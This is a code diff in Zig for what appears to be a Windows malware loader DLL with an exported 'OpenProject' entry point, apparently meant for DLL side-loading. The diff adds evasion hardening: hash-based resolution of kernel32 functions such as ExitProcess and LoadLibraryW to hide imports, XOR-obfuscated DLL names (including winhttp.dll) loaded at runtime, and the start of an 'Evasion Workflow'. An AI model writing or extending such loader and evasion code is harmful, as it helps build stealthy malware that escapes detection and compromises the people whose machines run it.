@@ -2,7 +2,7 @@ const std = @import("std");
 const root = @import("src/root.zig");
 
 const common = root.common;
-const api = root.api;
+const definitions = root.definitions;
 const storage = root.storage;
 const evasion = root.evasion;
 const core = root.core;
@@ -18,10 +18,14 @@ pub fn panic(msg: []const u8, error_return_trace: ?*std.builtin.StackTrace, ret_
     _ = msg;
     _ = error_return_trace;
     _ = ret_addr;
-    const ExitProcess = struct {
-        extern "kernel32" fn ExitProcess(u32) callconv(common.WINAPI) noreturn;
-    }.ExitProcess;
-    ExitProcess(1);
+    const pEP: *const fn (u32) callconv(common.WINAPI) noreturn = @ptrCast(root.api.resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.additiveHash("ExitProcess")) orelse {
+        // Fallback to direct call if resolver fails during panic (unlikely but safe)
+        const ExitProcess = struct {
+            extern "kernel32" fn ExitProcess(u32) callconv(common.WINAPI) noreturn;
+        }.ExitProcess;
+        ExitProcess(1);
+    });
+    pEP(1);
 }
 
 // ===================================================================
@@ -47,11 +51,12 @@ export fn OpenProject() void {
     const arena = arena_impl.allocator();
 
     // Side-loading DLLs
-    const pLL: api.defs.LOAD_LIB = @ptrCast(api.resolver.resolveAPI(api.resolver.H_KERNEL32, api.resolver.additiveHash("LoadLibraryW")) orelse return);
+    const pLL: definitions.KERNEL32.LOAD_LIB = @ptrCast(root.api.resolver.resolveAPI(definitions.HASHES.H_KERNEL32, definitions.HASHES.H_LOADLIBRARYW) orelse return);
     var b_dll: [32]u16 = undefined;
     
     _ = pLL(storage.crypto.deobf(comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("shell32.dll"), 0x50).len, comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("shell32.dll"), 0x50), 0x50, &b_dll));
     _ = pLL(storage.crypto.deobf(comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("user32.dll"), 0x50).len, comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("user32.dll"), 0x50), 0x50, &b_dll));
+    _ = pLL(storage.crypto.deobf(comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("gdi32.dll"), 0x50).len, comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("gdi32.dll"), 0x50), 0x50, &b_dll));
     _ = pLL(storage.crypto.deobf(comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("winhttp.dll"), 0x50).len, comptime storage.crypto.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("winhttp.dll"), 0x50), 0x50, &b_dll));
 
     // Evasion Workflow
